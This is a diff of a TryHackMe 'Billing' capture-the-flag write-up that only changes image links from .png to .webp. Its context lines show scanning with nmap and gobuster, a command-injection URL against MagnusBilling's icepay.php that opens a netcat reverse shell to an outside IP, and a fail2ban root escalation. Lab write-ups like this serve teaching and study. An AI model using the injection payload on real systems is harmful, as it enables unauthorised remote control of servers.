@@ -25,7 +25,7 @@ nmap -T4 -p- -Pn 10.48.179.17
 sudo nmap -sCV -p 22,80,5038 10.48.179.17
 ```
 
-![Nmap Output](./img/thm-billing/Nmap-output.png)
+![Nmap Output](./img/thm-billing/Nmap-output.webp)
 
 From the scan result, I noticed that:
 
@@ -35,7 +35,7 @@ From the scan result, I noticed that:
 
 As usual, I browsed the site first.
 
-![Billing: Website](./img/thm-billing/web.png)
+![Billing: Website](./img/thm-billing/web.webp)
 
 As shown here, it's a login page. I tried `admin:admin` but it didn't work. I also checked the page source but didn't find anything useful.
 
@@ -51,7 +51,7 @@ Next, I used [**Gobuster**](https://www.kali.org/tools/gobuster/) to enumerate t
 gobuster dir -u http://10.48.179.17/mbilling -w /usr/share/wordlists/dirb/big.txt -t 100
 ```
 
-![Gobuster Output](./img/thm-billing/gobuster-output.png)
+![Gobuster Output](./img/thm-billing/gobuster-output.webp)
 
 I accessed all the discovered directories, but none of them revealed anything particularly interesting.
 
@@ -91,7 +91,7 @@ I modified the URL:
 http://magnusbilling/lib/icepay/icepay.php?democ=testfile; nc -c /bin/bash 192.168.223.226 4418
 ```
 
-![Rev Shell](./img/thm-billing/rev-shell.png)
+![Rev Shell](./img/thm-billing/rev-shell.webp)
 
 And I successfully received a reverse shell.
 
@@ -112,7 +112,7 @@ cd /home/magnus
 cat user.txt
 ```
 
-![User Flag](./img/thm-billing/user-flag.png)
+![User Flag](./img/thm-billing/user-flag.webp)
 
 ---
 
@@ -171,11 +171,11 @@ sudo fail2ban-client stop x
 
 And I received a root shell.
 
-![Root Shell](./img/thm-billing/root-shell.png)
+![Root Shell](./img/thm-billing/root-shell.webp)
 
 I then navigated to `/root` and retrieved the **root flag**.
 
-![Root Flag](./img/thm-billing/root-flag.png)
+![Root Flag](./img/thm-billing/root-flag.webp)
 
 Bomba! Settleee.
 
